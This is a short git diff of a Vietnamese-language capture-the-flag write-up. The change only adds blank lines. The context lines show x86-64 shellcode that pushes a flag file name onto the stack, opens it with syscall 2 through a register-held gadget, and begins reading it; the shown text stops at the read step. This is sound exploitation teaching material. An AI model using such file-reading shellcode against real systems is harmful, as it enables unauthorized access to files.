@@ -34,6 +34,7 @@ lea r9, [rsp-0x60]               //đọc giá trị tại rsp-0x60 đưa vào r
 ```
 <img width="861" height="182" alt="Screenshot 2026-12-14 152704" src="https://github.com/user-attachments/assets/ee7153b1-018f-4edd-bc75-131fdca2b8a8" />
 - Giờ mình sẽ đưa chuỗi flag lên
+
 ```
 mov rdi, 0               
 push rdi               //đưa null byte lên Stack rồi mới đưa flag lên
@@ -41,6 +42,7 @@ mov rdi, 8392585648256674918
 push rdi               //flag nằm trên null byte, khi đọc thì sẽ đọc từ từ đầu flag và gặp null byte để dừng đọc
 ```
 - Open
+
 ```
 mov rax, 2               //open
 mov rdi, rsp               //trỏ tới đầu stack, nơi chứa flag
@@ -49,6 +51,7 @@ mov rdx, 0
 call r9               
 ```
 - Read
+
 ```
 mov rdi, rax               //đưa file descriptor vào rdi
 mov rax, 0                     //read
